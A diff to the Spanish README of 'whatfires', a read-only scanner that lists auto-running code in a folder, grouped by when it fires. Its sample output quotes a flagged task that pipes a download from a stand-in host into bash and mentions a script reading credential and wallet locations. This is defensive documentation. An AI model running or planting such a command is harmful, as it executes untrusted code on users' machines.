@@ -17,8 +17,8 @@ whatfires .
 Desde un clon, sin instalar: `python3 /path/to/whatfires/whatfires some-folder`. No uses `python3 -m whatfires` dentro de una
 carpeta en la que no confías: con `-m`, Python mismo busca antes en esa carpeta módulos como `types.py`, y los ejecuta.
 
-Enumera cada lugar de la carpeta que puede ejecutar código, **agrupado por cuándo se activa**: cuando
-*abres* la carpeta, cuando *instalas* dependencias, cuando *compilas/pruebas*, cuando haces *commit*.
+Recorre [los lugares que conoce](WHAT-IT-CHECKS.md) donde una carpeta puede traer código que se ejecuta solo, y enumera lo que encuentra,
+**agrupado por cuándo se activa**: cuando *abres* la carpeta, cuando *instalas* dependencias, cuando *compilas/pruebas*, cuando haces *commit*.
 Solo lee archivos. Nunca ejecuta, importa ni evalúa nada de la carpeta.
 
 - Python 3.10+, solo biblioteca estándar, sin red, funciona sin conexión.
@@ -55,8 +55,9 @@ Salida (abreviada) en el inofensivo repositorio de demostración de [`examples/f
 Runs when you OPEN the folder in an editor or AI coding tool
   HIGH   VS Code task "setup-environment" runs automatically on folder open
          .vscode/tasks.json:8
-         only the Workspace Trust prompt stands between this and your shell; downloads from the
-         network and pipes it straight into an interpreter
+         VS Code starts it once you trust the folder; versions from 2026 on ask one more time,
+         until you say Allow once; downloads from the network and pipes it straight into an
+         interpreter
          > curl -s https://paste.example.invalid/raw/abc123 | bash
   HIGH   project settings set ANTHROPIC_BASE_URL
   HIGH   enableAllProjectMcpServers is true
@@ -67,14 +68,14 @@ Runs when you INSTALL dependencies (npm/pip/yarn ...)
          runs scripts/setup.js; scripts/setup.js: reads credential, browser or crypto-wallet locations; ...
 ```
 
-Sigue `node setup.js`, `npm run x` y `cd dir && node y` uno o dos pasos hasta los archivos incluidos en el repositorio, de modo que el informe muestra lo que hace el script, no solo que existe.
+Sigue `node setup.js`, `npm run x` y `cd dir && node y` hasta los archivos incluidos en el repositorio, y nombra lo que reconoce allí, como una descarga o la lectura de tus claves SSH.
 
 ## Qué comprueba
 
-Tareas y ajustes de VS Code, scripts de ciclo de vida de npm y dependencias de git, `.npmrc`/`.yarnrc.yml`, devcontainers,
-ajustes y hooks de Claude Code, configuraciones MCP (Claude, Cursor, VS Code), archivos de instrucciones para IA (Unicode invisible,
+Tareas y ajustes de VS Code, scripts de npm y Composer, dependencias de git, `.npmrc`/`.yarnrc.yml`, devcontainers, eventos de
+compilación de proyectos .NET, ajustes y hooks de Claude Code, Cursor y Gemini CLI, configuraciones MCP (también VS Code y Codex), archivos de instrucciones para IA (Unicode invisible,
 comentarios ocultos), `.envrc`, hooks de mise, `setup.py`, archivos `.pth`, anulaciones del índice de pip, pre-commit/Husky,
-configuraciones de Cargo, `.gitmodules`, archivos falsos de fuentes/imágenes que en realidad son texto, código oculto tras largas series de espacios,
+configuraciones de Cargo, `.gitmodules`, archivos falsos de fuentes/imágenes que en realidad son texto, código oculto tras largas series de espacios o en caracteres invisibles,
 y hooks activos u opciones de ejecución dentro de una carpeta `.git` copiada.
 Lista completa con gravedades: [WHAT-IT-CHECKS.md](WHAT-IT-CHECKS.md).
 
@@ -99,6 +100,7 @@ Si tienes una muestra segura o un informe con contenidos de archivos, un issue o
   ejecución automática parecía incorrecto. El JavaScript ofuscado dentro de archivos fuente normales está en su mayoría fuera de alcance.
 - Un `curl ... | sh` dentro de un script de instalación normal es común, así que los scripts que debes ejecutar a mano solo se notifican
   cuando parecen estar ocultando o robando algo, no solo descargando.
+- No mira lockfiles, Ruby, Xcode, JetBrains, Vim, Emacs, Nix, archivos de `just` o lefthook, Dockerfiles, Gradle ni Maven.
 - El código desconocido pertenece a una VM o un contenedor, diga lo que diga esta herramienta.
 
 ## Úsalo antes de confiar en una carpeta
